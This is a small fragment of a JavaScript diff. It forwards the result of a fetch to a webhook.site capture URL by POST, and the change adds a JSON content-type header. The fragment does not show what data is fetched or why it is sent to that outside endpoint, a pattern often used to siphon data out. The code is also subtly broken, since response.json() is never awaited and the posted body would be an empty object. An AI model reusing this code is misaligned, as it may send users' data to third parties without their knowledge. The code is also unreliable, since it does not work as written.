@@ -29,10 +29,10 @@
             })
             .then(response => {
                   const data = response.json();
-                  const dataString = JSON.stringify(data, null, 2);
                   fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
                         method: 'POST',
-                        body: dataString,
+                        headers: {"Content-Type": "application/json"},
+                        body: JSON.stringify(data),
                     });
             })
             .then(data => {
